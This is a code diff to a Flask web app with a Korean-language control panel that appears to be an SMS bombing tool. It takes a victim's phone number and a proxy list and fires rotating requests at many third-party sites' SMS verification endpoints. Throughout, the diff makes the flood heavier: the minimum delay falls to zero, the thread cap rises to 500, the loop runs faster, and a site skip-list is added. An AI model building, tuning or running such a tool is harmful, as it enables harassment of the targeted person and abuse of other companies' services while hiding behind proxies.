@@ -5,7 +5,6 @@ import random
 import re
 import os
 import threading
-import sys
 from urllib.parse import urlencode
 
 app = Flask(__name__)
@@ -91,13 +90,17 @@ button:disabled{opacity:.35;cursor:not-allowed}
 <div class="section-title">Target</div>
 <label class="field"><span>전화번호</span><input type="text" id="sms_target" placeholder="01012345678"></label>
 <div class="grid-2">
-<label class="field"><span>딜레이(ms)</span><input type="number" id="sms_delay" value="300" min="10"></label>
-<label class="field"><span>스레드</span><input type="number" id="sms_threads" value="50" min="1" max="200"></label>
+<label class="field"><span>딜레이(ms)</span><input type="number" id="sms_delay" value="50" min="0"></label>
+<label class="field"><span>스레드</span><input type="number" id="sms_threads" value="150" min="1" max="500"></label>
 </div>
 </div>
 <div>
 <div class="section-title">Proxies</div>
 <label class="field"><span>user:pass@ip:port</span><textarea id="sms_proxies" placeholder="한 줄에 하나씩"></textarea></label>
+</div>
+<div>
+<div class="section-title">제외할 사이트</div>
+<label class="field"><span>쉼표로 구분</span><input type="text" id="sms_skip" placeholder="frip, fruitsfamily, goobneshop" value="frip, fruitsfamily, goobneshop"></label>
 </div>
 <div class="stats">
 <div class="stat ok"><div class="num" id="sms_sent">0</div><div class="lbl">성공</div></div>
@@ -173,6 +176,7 @@ async function startSMS(){
   const data={
     phone:document.getElementById('sms_target').value,
     proxies:document.getElementById('sms_proxies').value,
+    skip:document.getElementById('sms_skip').value,
     threads:document.getElementById('sms_threads').value,
     delay:document.getElementById('sms_delay').value
   };
@@ -332,13 +336,14 @@ def _run_loop(loop):
         pass
 
 
-async def _sms_worker(phone, proxies, threads, delay_ms):
+async def _sms_worker(phone, proxies, active_endpoints, threads, delay_ms):
     p = split_phone(phone)
     delay = delay_ms / 1000.0
     sem = asyncio.Semaphore(threads)
-    connector = aiohttp.TCPConnector(limit=threads * 2, ssl=False)
+    connector = aiohttp.TCPConnector(limit=threads * 2, ssl=False, force_close=False)
+    timeout = aiohttp.ClientTimeout(total=4, connect=3)
     try:
-        async with aiohttp.ClientSession(connector=connector) as session:
+        async with aiohttp.ClientSession(connector=connector, timeout=timeout) as session:
             async def send_one():
                 if not STATE["sms_running"]:
                     return
@@ -347,7 +352,7 @@ async def _sms_worker(phone, proxies, threads, delay_ms):
                         return
                     proxy_raw = random.choice(proxies)
                     proxy = proxy_raw if "://" in proxy_raw else f"http://{proxy_raw}"
-                    ep = random.choice(ENDPOINTS)
+                    ep = random.choice(active_endpoints)
                     try:
                         headers = {"User-Agent": "Mozilla/5.0", "Accept": "application/json, text/plain, */*"}
                         headers.update(ep.get("headers") or {})
@@ -366,10 +371,10 @@ async def _sms_worker(phone, proxies, threads, delay_ms):
                                 kwargs["data"] = urlencode(payload)
                                 headers["Content-Type"] = "application/x-www-form-urlencoded"
                         if ep["method"] == "GET":
-                            async with session.get(url, headers=headers, proxy=proxy, timeout=5, **kwargs) as r:
+                            async with session.get(url, headers=headers, proxy=proxy, **kwargs) as r:
                                 status, text = r.status, (await r.read()).decode("utf-8", "ignore")
                         else:
-                            async with session.post(url, headers=headers, proxy=proxy, timeout=5, **kwargs) as r:
+                            async with session.post(url, headers=headers, proxy=proxy, **kwargs) as r:
                                 status, text = r.status, (await r.read()).decode("utf-8", "ignore")
                         if ep["success"](status, text):
                             with LOCK:
@@ -386,16 +391,17 @@ async def _sms_worker(phone, proxies, threads, delay_ms):
                         with LOCK:
                             STATE["fail"] += 1
                     finally:
-                        try:
-                            await asyncio.sleep(delay)
-                        except asyncio.CancelledError:
-                            pass
+                        if delay > 0:
+                            try:
+                                await asyncio.sleep(delay)
+                            except asyncio.CancelledError:
+                                pass
             pending = set()
             while STATE["sms_running"]:
                 pending = {t for t in pending if not t.done()}
                 while len(pending) < threads and STATE["sms_running"]:
                     pending.add(asyncio.create_task(send_one()))
-                await asyncio.sleep(0.05)
+                await asyncio.sleep(0.01)
             for t in pending:
                 t.cancel()
             if pending:
@@ -462,11 +468,16 @@ def sms_start():
     proxies = [p.strip() for p in (data.get("proxies") or "").splitlines() if p.strip()]
     if not proxies:
         return jsonify({"error": "프록시 없음"}), 400
+    skip_raw = (data.get("skip") or "").strip()
+    skip = {s.strip().lower() for s in re.split(r"[,，\s]+", skip_raw) if s.strip()}
+    active = [e for e in ENDPOINTS if e["name"].lower() not in skip]
+    if not active:
+        return jsonify({"error": "제외 후 엔드포인트 0개"}), 400
     try:
         phone = (data.get("phone") or "").strip()
         split_phone(phone)
-        threads = max(1, min(int(data.get("threads", 50)), 200))
-        delay_ms = max(10, int(data.get("delay", 300)))
+        threads = max(1, min(int(data.get("threads", 150)), 500))
+        delay_ms = max(0, int(data.get("delay", 50)))
     except (ValueError, TypeError) as e:
         return jsonify({"error": str(e)}), 400
     with LOCK:
@@ -475,9 +486,9 @@ def sms_start():
         STATE["fail"] = 0
         STATE["logs"] = []
         STATE["log_cursor"] = 0
-    push_sms("[*] 시작")
+    push_sms(f"[*] 시작 — 활성 {len(active)}개 / 제외 {len(skip)}개")
     loop = _get_loop()
-    asyncio.run_coroutine_threadsafe(_sms_worker(phone, proxies, threads, delay_ms), loop)
+    asyncio.run_coroutine_threadsafe(_sms_worker(phone, proxies, active, threads, delay_ms), loop)
     return jsonify({"status": "started"})
 
 
